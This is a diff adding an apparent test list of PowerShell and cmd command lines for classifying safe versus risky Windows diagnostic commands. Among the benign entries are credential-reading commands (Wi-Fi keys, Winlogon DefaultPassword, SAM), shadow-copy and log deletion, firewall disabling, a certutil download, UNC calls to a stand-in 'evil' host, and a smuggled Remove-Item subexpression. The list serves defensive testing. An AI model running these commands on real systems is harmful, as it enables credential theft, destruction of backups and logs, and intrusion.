@@ -1,0 +1,415 @@
+Get-Process
+Get-Process -Name svchost
+Get-Process svchost
+GET-PROCESS -NAME svchost
+Get-Process -Name svchost # comment
+Get-ChildItem -Path C:\Windows -Recurse -Depth 2
+Get-ChildItem C:\Windows -Recurse
+Get-ChildItem -Path C:\ -Recurse -Depth 5
+gci C:\Windows
+Microsoft.PowerShell.Management\Get-ChildItem C:\
+Microsoft.PowerShell.Utility\Get-ChildItem C:\
+& Get-Process
+. Get-Process
+& { Get-Process }
+& 'Get-Process'
+Get-CimInstance -Comp server1 -ClassName Win32_BIOS
+Get-CimInstance -cn server1 Win32_BIOS
+Get-CimInstance Win32_BIOS
+Get-CimInstance -ClassName Win32_Product
+Get-CimInstance -ClassName Win32_Process
+Get-CimInstance -ClassName Win32_Process -Property Name,ProcessId
+Get-CimInstance -ClassName Win32_Process -Property Name,CommandLine
+Get-CimInstance -Query 'SELECT Name FROM Win32_Service WHERE State = ''Running'''
+Get-CimInstance -Namespace root\SecurityCenter2 -ClassName AntiVirusProduct
+Get-CimInstance -ClassName Win32_Environment
+Get-CimInstance -ClassName SoftwareLicensingService
+Get-Service -Name Spooler | Select-Object -Property Name,Status
+Get-Service | Where-Object Status -eq Running
+Get-Service | Where-Object -Property Status -EQ -Value Running
+Get-Service | Where-Object { $_.Status -eq 'Running' }
+Get-Service | ForEach-Object Stop
+Get-Service | % { $_.Name }
+Get-Service | Sort-Object -Property Name -Descending | Format-Table -AutoSize
+Get-Process | Select-Object @{n='x';e={1}}
+$x = Get-Process
+$env:Path = 'x'
+Get-Process > C:\out.txt
+Get-Process 2>&1
+Get-Process 2> err.txt
+Get-Process 3>&1
+Get-Process -Name svchost 2>$null
+Get-Item ${C:\Windows\System32\drivers\etc\hosts}
+Get-Item $env:SystemRoot
+Get-ChildItem "$env:SystemRoot\System32"
+Get-ChildItem $env:USERPROFILE
+Get-ChildItem Env:
+Get-Item @params
+Get-Process -Name $name
+Get-Process -Name $_
+Get-Process -Name $global:x
+Get-Process -Name $using:x
+Get-Process -Name ${env:ProgramFiles(x86)}
+[IO.File]::Delete('C:\x')
+[math]::Round(3.7)
+Get-Process | Select-Object -First ([math]::Round(2.6))
+(Get-Process).Kill()
+Get-Process -Id ([int]'4')
+Get-Process -Id ([System.Diagnostics.Process]'x')
+Get-WinEvent -LogName System -MaxEvents 20
+Get-WinEvent -LogName System
+Get-WinEvent -LogName Security -MaxEvents 5
+Get-WinEvent -LogName 'Microsoft-Windows-PowerShell/Operational' -MaxEvents 5
+Get-WinEvent -FilterHashtable @{LogName='System'; Level=2; StartTime=(Get-Date).AddDays(-1)} -MaxEvents 50
+Get-WinEvent -FilterHashtable @{LogName='System'; Path='C:\x.evtx'} -MaxEvents 5
+Get-WinEvent -Path C:\x.evtx -MaxEvents 5
+Get-WinEvent -ListLog *
+Get-WinEvent -LogName * -MaxEvents 5
+Get-WinEvent -FilterHashtable @{LogName='Microsoft-Windows-PowerShell/Operational'; Id=4104} -MaxEvents 5
+Get-WinEvent -MaxEvents 5
+Get-Content C:\Windows\INF\setupapi.dev.log -Tail 100
+Get-Content "$env:SystemRoot\Logs\CBS\CBS.log" -Tail 50
+Get-Content C:\Users\x\secret.txt -Tail 10
+Get-Content C:\Windows\INF\setupapi.dev.log
+Get-Content C:\Windows\INF\setupapi.dev.log -Tail 100 -Wait
+Get-Content -Path C:\Windows\System32\drivers\etc\hosts -TotalCount 50
+Get-Content C:\Windows\INF\setupapi.dev.log -Tail 1000
+Get-ItemProperty 'HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Uninstall\*'
+Get-ItemProperty 'HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon'
+Get-ItemProperty 'HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVersion'
+Get-ItemProperty 'HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVersion' -Name ProductName,CurrentBuild
+Get-ItemProperty 'HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVersion' -Name DigitalProductId
+Get-ChildItem 'HKCU:\Software\SimonTatham\PuTTY\Sessions'
+Get-ChildItem Registry::HKEY_LOCAL_MACHINE\SYSTEM\CurrentControlSet\Services\Tcpip
+Get-ItemProperty 'HKLM:\SYSTEM\CurrentControlSet\Services\..\..\SAM'
+Get-ItemPropertyValue -Path 'HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVersion' -Name ProductName
+Get-Item 'HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVersion'
+Get-ChildItem 'HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Fonts'
+Get-ItemProperty -Path HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Run
+Get-ChildItem -Path HKLM:\SAM
+Get-ChildItem Cert:\LocalMachine\My
+Get-ChildItem Variable:
+Get-ChildItem Function:
+Get-ChildItem WSMan:\localhost
+Get-Item C:\x.txt:Zone.Identifier
+Get-Item -Path C:\x -Stream *
+Test-Path \\evil\share
+Get-Item '\\?\C:\Windows'
+Get-AuthenticodeSignature -FilePath //evil/x.exe
+Get-ChildItem FileSystem::\\evil\share
+Get-ChildItem -LiteralPath '\\.\PhysicalDrive0'
+Get-Item ('\' + '\evil\x')
+sfc /verifyfile=\\evil\x
+reg query \\evil\HKLM\Software
+Remove-Item \\evil\x
+Get-Item -Path "\??\UNC\evil\x"
+Get-AuthenticodeSignature C:\Windows\explorer.exe
+Get-FileHash C:\Windows\notepad.exe -Algorithm SHA256
+ipconfig
+ipconfig /all
+ipconfig.exe /all
+ipconfig /flushdns
+ipconfig /displaydns
+ipconfig /release
+ipconfig.exe /all 2>&1
+netsh wlan show profiles
+netsh wlan show profile name="Home" key=clear
+netsh interface ipv4 show config
+netsh advfirewall set allprofiles state off
+netsh wlan show wlanreport
+netsh int ip reset
+netsh -r server wlan show profiles
+netsh interface show interface
+netsh
+ping -n 4 8.8.8.8
+ping -t 8.8.8.8
+ping 8.8.8.8
+ping -n 100 8.8.8.8
+ping -n 4 -l 64 example.com
+ping -n 0x4 example.com
+tracert -d -h 20 example.com
+nslookup example.com
+nslookup
+nslookup -type=mx example.com 1.1.1.1
+nslookup - 1.1.1.1
+arp -a
+arp -d *
+route print
+route -f
+route delete 0.0.0.0
+getmac /v /fo csv
+netstat -ano
+netstat -ano 5
+netstat -b
+driverquery /v /fo csv
+pnputil /enum-drivers
+pnputil /enum-devices /problem
+pnputil /delete-driver oem1.inf
+systeminfo
+systeminfo /s server
+tasklist /svc
+tasklist /v
+sc.exe query wuauserv
+sc.exe stop wuauserv
+sc query wuauserv
+sc.exe qc wuauserv
+schtasks /query /fo csv /v
+schtasks /create /tn x /tr calc
+powercfg /list
+powercfg /requests
+powercfg /batteryreport
+powercfg /setactive SCHEME_MAX
+dism /online /get-features
+dism /online /cleanup-image /checkhealth
+dism /online /cleanup-image /restorehealth
+sfc /verifyonly
+sfc /scannow
+wevtutil qe System /c:20 /rd:true /f:text
+wevtutil qe System /rd:true
+wevtutil cl System
+wevtutil qe Security /c:5
+wevtutil el
+fsutil fsinfo drives
+fsutil dirty query C:
+fsutil dirty set C:
+bcdedit /enum all
+bcdedit /enum '{current}'
+bcdedit /set '{current}' safeboot minimal
+reg query HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Run
+reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon" /v DefaultPassword
+reg add HKCU\x /v y /d z
+reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion" /v ProductName
+reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion"
+whoami /all
+where.exe ping
+where ping
+chkdsk C:
+chkdsk C: /f
+manage-bde -status
+manage-bde -protectors -get C:
+vssadmin list shadows
+vssadmin delete shadows /all
+w32tm /query /status
+w32tm /resync
+gpresult /r
+gpresult /h report.html
+tzutil /g
+nvidia-smi -q
+nvidia-smi --query-gpu=name,temperature.gpu --format=csv
+nvidia-smi -pl 100
+cmd /c dir
+cmd.exe /c dir
+powershell -Command Get-Process
+pwsh -c Get-Process
+Start-Process notepad
+start notepad
+iex 'Get-Process'
+Invoke-Expression 'x'
+Get-Clipboard
+Get-History
+Get-DnsClientCache
+cmdkey /list
+Get-PSReadLineOption
+klist
+Get-WindowsUpdateLog
+Test-NetConnection
+Test-NetConnection example.com -Port 443
+Test-NetConnection -ComputerName example.com -TraceRoute
+curl https://example.com
+wget https://example.com
+where Name -eq x
+sc C:\x.txt 'data'
+rm C:\x
+kill 4
+net user
+certutil -urlcache -f http://x/y z
+Get-Date; Get-Date; Get-Date; Get-Date; Get-Date; Get-Date
+Get-Date; Get-Date; Get-Date; Get-Date; Get-Date
+Get-Date<NL>Get-TimeZone
+foreach ($p in Get-Process) { $p }
+function f { Get-Process }
+if ($true) { Get-Process }
+try { Get-Process } catch {}
+trap { 1 } Get-Process
+#requires -Modules Foo<NL>Get-Process
+using module Foo<NL>Get-Process
+param($x) Get-Process
+begin { Get-Process }
+data { 'x' }
+while ($true) { }
+throw 'x'
+Get-ChildItem "$env:SystemRoot\INF"
+Get-Process -Name "$(Remove-Item C:\x)"
+Get-Process -Name "x$(1+1)"
+Get-Process -Name "a${env:OS}b"
+Get-Process -Name "a`tb$env:OS"
+Get-WinEvent -LogName System -MaxEvents (10 * 5)
+Get-Process -Id (2 + 2)
+Get-Date -Date ([datetime]'2026-01-01')
+Get-Date -Date ([datetime]::Today)
+Get-Date -Date (Get-Date).AddHours(-3)
+Get-Process -Id (1..3)
+Get-Process -Id (1..100000)
+Write-Output ('{0}-{1}' -f 'a', 5)
+Write-Output ('a','b' -join ',')
+Get-ChildItem -Path ([System.IO.Path]::GetTempPath())
+Get-Process -Id ([timespan]::FromMinutes(5).TotalSeconds)
+1 + 1
+'abc'
+Get-Process -Name ('svc' + 'host')
+Get-ChildItem -Recurse:$false C:\
+Get-Process -Id $a[0]
+Get-Process @p
+Get-Process --% -Name x
+ping --% -n 4 x
+Get-Help Get-Process -Online
+Get-Help Get-Process -Full
+Get-BitLockerVolume
+Get-BitLockerVolume -MountPoint C:
+Get-AppxPackage -AllUsers
+Get-Process -IncludeUserName
+Get-WindowsDriver -Online
+Get-WindowsDriver -Path C:\mount
+Get-Counter -Counter '\Processor(_Total)\% Processor Time' -SampleInterval 1 -MaxSamples 5
+Get-Counter -Continuous
+Get-NetAdapter | Format-List *
+Get-NetFirewallRule -PolicyStore ActiveStore
+Get-ScheduledTask -TaskPath '\Microsoft\Windows\'
+Get-ChildItem -Path C:\ -Directory -Rec -Depth 1
+Get-ChildItem -D 1
+Get-ChildItem -Foo
+Get-ChildItem -ea SilentlyContinue C:\
+Get-ChildItem -ErrorAction Inquire
+Get-ChildItem -ov x
+Get-Process -Name svchost -Name x
+Get-Process -Name
+Compare-Object a b c
+Write-Output a b c
+Get-ComputerInfo -Property OsName,CsName
+Get-Date -Format o
+Test-Connection example.com -Count 2
+Test-Connection example.com -Source evil
+Resolve-DnsName example.com -Server 1.1.1.1
+Get-Process | ipconfig
+ipconfig /all | Select-String IPv4
+Get-Process -Name 'a', 'b'
+Get-Process -Id 4
+Get-ChildItem C:\ | Out-File x.txt
+Get-ChildItem C:\ | Tee-Object -FilePath x
+Get-ChildItem C:\ | Export-Csv x.csv
+Get-Command -Name Get-Process -Syntax
+Get-Module -ListAvailable
+Get-LocalUser
+Get-MpComputerStatus
+Get-Process | ConvertTo-Json -Depth 10
+Get-Process | Out-String -Width 200
+Get-WmiObject Win32_BIOS
+Get-WmiObject -Class Win32_Process -Property Name
+Get-WmiObject -List
+Get-Process -Name x -ErrorAction:SilentlyContinue
+Get-PSDrive
+Get-Process -Name ([string]::Join(',', 'a'))
+Get-Process -Name ([Environment]::UserName)
+[Convert]::FromBase64String('x')
+Get-Process -Name (Get-Content x)
+"a" | Select-String a
+Write-Output @'<NL>hello<NL>'@
+Get-Process |
+Get-Process -Name (
+Get-Process -Name svchost; $x = 1
+Get-Process -Name svchost | Select-Object -ExpandProperty Id
+Get-NetIPConfiguration -Detailed
+Get-Process -Name svchost extra
+Get-Process -Name svchost -Verbose
+Get-Process -Id 0x10
+Get-Process -Id 1kb
+Get-Process -Id 4.5
+Get-ChildItem C:\Windows | Measure-Object -Property Length -Sum
+Get-Process | Group-Object -Property Name -NoElement | Sort-Object Count -Descending | Select-Object -First 10
+Get-Process -Name svchost,explorer
+Get-NetTCPConnection -State Listen | Select-Object LocalAddress,LocalPort,OwningProcess
+Get-PnpDevice -PresentOnly -Status ERROR
+Get-HotFix | Sort-Object InstalledOn -Descending | Select-Object -First 5
+nslookup -type=mx example.com
+Get-Date -Date ([datetime]::Now.AddDays(-1))
+Get-Process -Name ([char]65)
+Select-String -Pattern x -Path C:\x.txt
+Get-Process | Select-String svc
+Get-ChildItem -Path C:\ -Filter *.log -File
+Get-Process -Name "$env:USERNAME"
+Get-Service -ComputerName srv
+Get-Process -Name (Get-Date)
+Get-NetAdapter -Name 'Ethernet ü'
+Get-Process -Name 'x' -Name:'y'
+Get-WinEvent -FilterHashtable @{LogName='System'; StartTime=[datetime]::Today} -MaxEvents 10
+Get-PhysicalDisk | Get-StorageReliabilityCounter | Select-Object DeviceId,Temperature,Wear,ReadErrorsTotal,WriteErrorsTotal,PowerOnHours
+Stop-Service -Name Spooler
+'HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon' | Get-ItemProperty | Select-Object -ExpandProperty DefaultPassword
+'HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVersion' | Get-ItemProperty -Name DigitalProductId
+'HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVersion' | Get-ItemProperty
+'HKCU:\Software\Microsoft\Windows\CurrentVersion\Explorer\RunMRU' | Get-ItemProperty
+'Env:' | Get-ChildItem
+'Cert:\CurrentUser\My' | Get-ChildItem
+Write-Output 'HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon' | Get-Item
+Get-ItemProperty 'HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVersion' -Name ProductName | Get-ItemProperty
+Get-ChildItem 'HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Uninstall' | Get-ItemProperty
+Get-ChildItem 'HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Uninstall' | Sort-Object -Property Name | Get-ItemProperty
+Get-Item C:\Windows\INF\setupapi.dev.log | Get-Content -Tail 5
+Get-ChildItem C:\Users -Recurse -Depth 2 | Get-Content -Tail 5
+Get-ChildItem C:\Windows\Logs | Get-WinEvent -MaxEvents 5
+Get-Process | Get-ChildItem
+'System' | Get-WinEvent -MaxEvents 5
+Get-ItemPropertyValue 'HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVersion' -Name ProductName | Get-Item
+Get-ScheduledTask | Get-ScheduledTaskInfo
+Get-PnpDevice -PresentOnly | Get-PnpDeviceProperty
+Get-ChildItem 'HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Uninstall' | Select-Object -ExpandProperty PSParentPath | Get-ItemProperty
+ipconfig /all | Get-Item
+Get-ChildItem C:\Users\*\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadLine | Select-String -Pattern .
+Get-ChildItem C:\Users -Recurse -Depth 3 -Filter *.txt | Group-Object -Property Extension | Select-Object -ExpandProperty Group | Select-String -Pattern .
+Get-Process | Out-String -Stream | Select-String svchost
+Get-Content C:\Windows\Logs\CBS\CBS.log -Tail 50 | Select-String error
+Get-ChildItem C:\Windows -Name | Select-String log
+Get-Item C:\Windows\System32\drivers\etc\hosts | Select-String -Pattern .
+Get-PhysicalDisk | Select-Object -ExpandProperty SerialNumber
+Get-CimInstance -ClassName Win32_BIOS | Select-Object -ExpandProperty SerialNumber
+Get-PhysicalDisk | Format-Wide -Property SerialNumber
+Get-PhysicalDisk | Format-Table -Property SerialNumber -HideTableHeaders
+Get-PhysicalDisk | Group-Object -Property SerialNumber
+Get-ChildItem C:\ | Format-Wide
+Get-PhysicalDisk | Select-Object -ExpandProperty Serial*
+Get-PhysicalDisk | Select-Object -ExpandProperty FriendlyName
+Get-CimInstance -ClassName Win32_BIOS | ConvertTo-Json
+netsh wlan show profile Home clear
+netsh wlan show profile name=Home k=clear
+netsh wlan show profile name=Home interface=Wi-Fi
+Get-WinEvent -LogName 'Windows PowerShell' -MaxEvents 5
+Get-WinEvent -ProviderName PowerShell -MaxEvents 5
+Get-WinEvent -FilterHashtable @{LogName='Windows PowerShell'; Id=800} -MaxEvents 5
+wevtutil qe "Windows PowerShell" /c:5
+Get-WinEvent -LogName 'Microsoft-Windows-PowerShell/Admin' -MaxEvents 5
+Resolve-DnsName example.com -CacheOnly
+Resolve-DnsName example.com
+Get-Command -Name C:\scripts\backup.ps1
+Get-Command .\backup.ps1
+Get-Help -Name C:\scripts\backup.ps1
+Get-Command backup.ps1
+Get-Command *.ps*
+Get-Command Microsoft.PowerShell.Management\Get-ChildItem
+'C:\scripts\backup.ps1' | Get-Command
+Get-Command -Module C:\x\m.psm1
+Get-Command Get-Process
+Get-SmbConnection
+Get-Counter
+Get-Counter -ListSet Processor
+'\Processor(_Total)\% Processor Time' | Get-Counter
+fsutil fsinfo volumeinfo C:
+fsutil volume diskfree C:
+fsutil 8dot3name query C:
+fsutil behavior query disabledeletenotify
+Get-Command -Name .\backup.ps1
+Get-Command -Name *.ps*
+Get-Command -Name backup.ps1
+Get-Command -Name Microsoft.PowerShell.Management\Get-ChildItem
+Get-Command -Name Get-Process
+Get-ComputerRestorePoint
+Get-ComputerRestorePoint -LastStatus
